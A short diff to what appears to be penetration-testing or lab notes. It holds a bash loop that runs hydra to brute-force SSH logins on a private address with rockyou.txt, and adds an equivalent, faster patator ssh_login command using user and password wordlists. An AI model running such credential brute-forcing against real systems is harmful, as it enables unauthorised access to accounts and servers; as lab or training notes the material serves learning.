@@ -185,3 +185,7 @@ Run our command in a loop using our user list:
 `while read i; do echo -e ${i};hydra -t 4 -f -l ${i} -P rockyou.txt ssh://172.16.30.55;done<users2.txt`
 
 ![image](https://user-images.githubusercontent.com/94591811/172065352-fef86afb-be21-468c-a1cd-c8e4f98dd23d.png)
+
+Using patator vs hydra is much faster and straight forward:
+
+`patator ssh_login host=172.16.10.100 user=FILE0 password=FILE1 0=users2.txt 1=mega_wordlist.txt -x ignore:mesg=’Authentication failed’`
